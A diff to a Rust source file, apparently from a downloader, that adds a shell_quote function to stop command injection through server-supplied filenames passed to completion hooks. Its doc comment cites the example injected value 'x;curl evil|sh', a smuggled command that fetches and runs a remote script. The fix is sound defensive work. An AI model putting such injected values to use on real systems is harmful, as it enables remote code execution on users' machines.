@@ -1,6 +1,21 @@
 use std::fs::File;
 use std::io;
 
+/// Quote a value so a POSIX shell treats it as one literal word.
+///
+/// Completion hooks are run through `sh -c`, and the value substituted for
+/// `{}` is the download's filename. That filename is not trustworthy: a server
+/// chooses it from a `Content-Disposition` header, which is on by default, so a
+/// hostile host could send `x;curl evil|sh` and have it execute as a second
+/// command in the user's shell. Splicing the raw path in is what made that
+/// reachable; quoting is the fix, and the caller still gets a working `{}`.
+///
+/// Single quotes suppress every form of expansion. The only character needing
+/// care is `'` itself, which is closed, escaped, and reopened.
+pub fn shell_quote(value: &str) -> String {
+    format!("'{}'", value.replace('\'', r"'\''"))
+}
+
 /// Pre-allocate space for a file on disk.
 /// Uses `fallocate` on Linux, `F_PREALLOCATE` on macOS, and falls back
 /// to `set_len` (sparse files) on other platforms.
